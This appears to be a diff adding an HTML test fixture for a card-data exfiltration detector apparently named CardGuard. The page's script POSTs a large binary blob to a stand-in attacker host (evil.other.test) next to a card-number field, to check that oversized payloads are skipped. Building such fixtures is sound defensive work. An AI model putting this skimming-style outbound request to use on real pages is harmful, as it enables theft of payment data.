@@ -1,0 +1,31 @@
+<!doctype html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Large upload simulation</title>
+  </head>
+  <body>
+    <form>
+      <label for="card">Card number</label>
+      <input id="card" autocomplete="cc-number" />
+      <button type="button">Upload</button>
+    </form>
+    <script>
+      // Sends a large binary upload to a simulated attacker origin. CardGuard
+      // must skip oversized payloads instead of buffering them.
+      const field = document.querySelector("#card");
+      document.querySelector("button").addEventListener("click", () => {
+        const padding = new Uint8Array(1024 * 1024).fill(0x30);
+        const payload = new Blob([padding, padding], {
+          type: "application/octet-stream",
+        });
+        void fetch("http://evil.other.test/upload", {
+          method: "POST",
+          mode: "no-cors",
+          body: payload,
+        });
+      });
+    </script>
+  </body>
+</html>
